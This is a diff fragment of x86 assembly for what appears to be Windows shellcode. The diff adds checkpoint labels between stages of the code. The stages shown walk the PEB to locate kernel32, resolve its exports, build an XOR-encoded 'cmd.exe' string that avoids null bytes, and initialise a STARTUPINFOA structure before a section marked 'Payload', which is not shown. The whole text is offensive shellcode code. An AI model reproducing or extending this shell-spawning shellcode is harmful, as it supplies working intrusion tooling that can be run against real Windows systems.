@@ -140,12 +140,14 @@ main:
     mov  ecx, 0x01010201
     xor  ecx, 0x01010101
     sub  esp, ecx
+ckpt_stack_ready:
 
     ; Bootstrap: find kernel32 via PEB walk
     call find_module
     call get_export_directory
     call get_export_tables
     call save_export_context
+ckpt_peb_done:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
@@ -266,6 +268,8 @@ main:
     mov  [ebp-0x40], eax
     add  esp, 0x08
 
+ckpt_api_ready:
+
 ; -- String Construction --
 
 ; --- cmd: "cmd.exe" (mov) ---
@@ -278,6 +282,8 @@ main:
     mov  eax, 0x01647964
     xor  eax, 0x01010101  ; decode -> 0x00657865
     mov  [edi+0x4], eax
+
+ckpt_strings_done:
 
 ; -- Structure Initialization --
 
@@ -329,6 +335,8 @@ startupinfoa_zero_loop:
     mov  [edi+0x04], eax
     mov  [edi+0x08], eax
     mov  [edi+0x0c], eax
+
+ckpt_structs_done:
 
 ; -- Payload --
 
